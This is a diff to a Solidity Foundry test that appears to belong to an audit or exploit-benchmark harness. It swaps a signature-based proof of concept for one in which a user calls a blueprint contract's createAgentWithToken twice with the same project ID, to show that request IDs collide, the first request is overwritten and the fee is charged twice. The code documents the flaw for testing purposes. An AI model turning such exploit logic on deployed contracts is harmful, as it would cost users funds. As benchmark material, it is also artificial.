@@ -1,59 +1,38 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_205_L02_r1 is ExhibitHarness {
-    function _sign(uint256 pk, bytes32 pid, string memory prop, string memory url)
-        private
-        view
-        returns (bytes memory)
-    {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, prop, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        return abi.encodePacked(r, s, v);
-    }
-
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
 
-        uint256 pk = 0xA11CE;
-        address signer = vm.addr(pk);
-        address relayer = address(0xBEEF);
-        address worker = address(0xCAFE);
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
 
-        _victim(signer);
-        _attacker(relayer);
-        _protocol(address(blueprint));
+        address user = address(0xBEEF);
+        _victim(user);
+        _attacker(user);
 
-        string memory prop = "base64Proposal";
-        string memory url1 = "https://one.example";
-        string memory url2 = "https://two.example";
+        mockToken.mint(user, 1000e18);
+        vm.prank(user);
+        mockToken.approve(address(blueprint), type(uint256).max);
 
-        bytes memory sig1 = _sign(pk, projectId, prop, url1);
-        bytes memory sig2 = _sign(pk, projectId, prop, url2);
+        bytes32 pid = keccak256("l02-project");
+        string memory proposal = "base64proposal";
+        string memory url1 = "https://server1";
+        string memory url2 = "https://server2";
 
-        vm.startPrank(relayer);
-        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequestWithSig(projectId, prop, url1, sig1);
+        vm.prank(user);
+        bytes32 r1 = blueprint.createAgentWithToken(pid, proposal, address(0), url1, address(mockToken));
 
-        bool secondOk;
-        bytes32 req2;
-        try blueprint.createProjectIDAndDeploymentRequestWithSig(projectId, prop, url2, sig2) returns (bytes32 r) {
-            secondOk = true;
-            req2 = r;
+        vm.prank(user);
+        try blueprint.createAgentWithToken(pid, proposal, address(0), url2, address(mockToken)) returns (bytes32 r2) {
+            // If the second call succeeds, the hardcoded index 0 collides the requestID
+            // and overwrites the first request's stored data while fees were charged twice.
+            assertEq(r1, r2, "requestIDs should collide on overwrite");
         } catch {
-            secondOk = false;
+            revert("second call reverted: no overwrite vulnerability");
         }
-        vm.stopPrank();
-
-        assertTrue(secondOk, "second signed request reverted");
-        assertTrue(req1 != req2, "requestID overwritten");
-
-        vm.startPrank(worker);
-        bool ok1 = blueprint.submitDeploymentRequest(projectId, req1);
-        bool ok2 = blueprint.submitDeploymentRequest(projectId, req2);
-        vm.stopPrank();
-
-        assertTrue(ok1 && ok2, "both requests not finalizable");
     }
 }
